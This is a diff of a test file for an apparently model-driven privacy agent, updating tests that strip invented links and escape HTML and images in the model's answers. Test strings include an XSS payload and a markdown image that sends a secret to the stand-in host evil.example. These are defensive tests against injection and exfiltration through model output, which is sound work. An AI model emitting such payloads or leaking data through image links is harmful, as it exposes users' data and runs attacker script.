@@ -47,7 +47,7 @@ def test_draft_body_and_errors_reach_the_model_redacted():
 
 # ---------------------------------------------------------------- step 2: forced answers keep their warnings
 
-def test_forced_answer_keeps_the_invented_link_warning():
+def test_forced_answer_still_has_the_invented_link_removed():
     from privacy_agent.scan import ui_agent
     backend = ScriptedBackend([
         ModelTurn(calls=[ToolCall("breach_lookup")]),
@@ -58,7 +58,7 @@ def test_forced_answer_keeps_the_invented_link_warning():
                         entries=[], routes={}))
     summary = out[-1][3]
     assert "step limit" in summary
-    assert "https://evil.example/optout" in summary and "Warning" in summary
+    assert "evil.example" not in summary and "[link removed]" in summary and "Removed 1 link" in summary
 
 
 # ---------------------------------------------------------------- step 3: breach names are untrusted
@@ -162,7 +162,7 @@ def test_model_answer_cannot_render_html_or_images():
     out = md_safe('Done. <img src=x onerror=alert(1)> ![x](https://evil.example/?d=secret) ![y] [ref]')
     assert "<img" not in out and "&lt;img" in out
     assert re.search(r"(?<!\\)!\s*\[", out) is None  # every image marker is escaped
-    assert "https://evil.example" in out  # still visible as text, flagged by ungrounded_links
+    assert "https://evil.example" in out  # md_safe keeps it; ui_agent strips unapproved links
 
 
 def test_trace_fence_cannot_be_closed_by_tool_data():
